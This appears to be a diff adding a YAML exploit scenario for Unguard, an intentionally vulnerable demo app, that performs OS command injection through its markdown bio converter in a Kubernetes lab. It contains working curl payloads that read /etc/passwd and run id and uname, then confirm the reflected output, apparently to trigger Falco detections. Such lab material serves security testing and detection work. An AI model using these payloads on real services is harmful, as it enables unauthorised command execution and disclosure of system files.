@@ -1,0 +1,89 @@
+id: unguard-cmd-injection
+name: Unguard Command Injection (markdown bio)
+desc: |
+  OS command injection in the Unguard profile-service
+  (BioController.markdownToHtml). A bio posted with markdown enabled is turned
+  into HTML via /bin/sh -c "echo '<bio>' | markdown" with no escaping, so a bio
+  like  ' & head -n 1 '/etc/passwd  runs an attacker command inside the
+  profile-service container. The output is piped through markdown and stored as
+  the bio, so it is reflected back via GET /user/{id}/bio.
+
+  Hits the profile-service directly in-cluster (no auth of its own); the same
+  bug is reachable from the Unguard UI profile page with "Enable markdown"
+  ticked. Keep injected output short: bio_text is VARCHAR(255) and the service
+  returns 500 (storing nothing) if it overflows - the command still runs.
+
+  Falco: spawns a shell and reads /etc/passwd inside a container (default
+  "Terminal shell in container" / "Read sensitive file untrusted").
+
+  If the exploit pod is stuck Pending on image pull, preload the image once:
+  kind load docker-image curlimages/curl:8.11.1 --name cloud-computing
+image: curlimages/curl:8.11.1
+env:
+  - name: PROFILE_SERVICE_ADDRESS
+    value: http://unguard-profile-service.unguard.svc.cluster.local
+    desc: profile-service URL (FQDN, since the exploit pod runs in another namespace). Bio routes are at the service root.
+  - name: USERID
+    value: "1"
+    desc: Integer user id the bio is stored under; any id works (no auth). Id 1 is the seeded admanager account.
+tags:
+  - command-injection
+  - rce
+  - unguard
+  - kubernetes
+links:
+  - https://github.com/dynatrace-oss/unguard
+  - https://owasp.org/www-community/attacks/Command_Injection
+  - https://cwe.mitre.org/data/definitions/77.html
+steps:
+  cmdi_read_etc_passwd:
+    name: Read /etc/passwd via the markdown bio
+    desc: |
+      Posts a markdown bio with payload  ' & head -n 1 '/etc/passwd , so the
+      profile-service runs `head -n 1 /etc/passwd` in its own container and
+      stores the output as the bio. Reads the bio back and checks it for the
+      root:...:0:0: line.
+    commands:
+      - echo "[*] OS command injection against the Unguard profile-service markdown bio converter"
+      - >-
+        echo "[*] Posting a markdown bio with payload:  ' & head -n 1 '/etc/passwd"
+      - >-
+        curl -sS -o /dev/null -w "[*] POST /user/$USERID/bio returned HTTP %{http_code}\n"
+        -X POST "$PROFILE_SERVICE_ADDRESS/user/$USERID/bio"
+        --data-urlencode "bioText=' & head -n 1 '/etc/passwd"
+        --data-urlencode "enableMarkdown=true"
+      - echo "[*] Reading the stored bio back (the command output is reflected here):"
+      - curl -sS "$PROFILE_SERVICE_ADDRESS/user/$USERID/bio" > /tmp/bio.json
+      - cat /tmp/bio.json
+      - echo ""
+      - |
+        if grep -Eq "root:.*:0:0:|:0:0:root" /tmp/bio.json; then
+          echo "[+] COMMAND INJECTION CONFIRMED - /etc/passwd of the profile-service container was read and reflected into the bio"
+        else
+          echo "[-] No /etc/passwd content found in the bio - check PROFILE_SERVICE_ADDRESS and that the markdown binary is present in the profile-service container"
+        fi
+  cmdi_command_exec:
+    name: Run arbitrary commands (id, uname) in the profile-service container
+    desc: |
+      Posts a markdown bio with payload  ' & id -un;uname '-sr  to run `id -un`
+      and `uname -sr` in the container. Checks the reflected bio for the kernel
+      string (Linux ...), which only command execution can produce; id -un =>
+      root also shows the service runs as root.
+    commands:
+      - >-
+        echo "[*] Posting a markdown bio with payload:  ' & id -un;uname '-sr"
+      - >-
+        curl -sS -o /dev/null -w "[*] POST /user/$USERID/bio returned HTTP %{http_code}\n"
+        -X POST "$PROFILE_SERVICE_ADDRESS/user/$USERID/bio"
+        --data-urlencode "bioText=' & id -un;uname '-sr"
+        --data-urlencode "enableMarkdown=true"
+      - echo "[*] Reading the stored bio back:"
+      - curl -sS "$PROFILE_SERVICE_ADDRESS/user/$USERID/bio" > /tmp/bio.json
+      - cat /tmp/bio.json
+      - echo ""
+      - |
+        if grep -Eq "Linux" /tmp/bio.json; then
+          echo "[+] ARBITRARY COMMAND EXECUTION CONFIRMED - id -un/uname -sr ran inside the profile-service container (which runs as root) and the output was reflected into the bio"
+        else
+          echo "[-] No command output found in the bio - the payload may not have executed; check the service logs"
+        fi
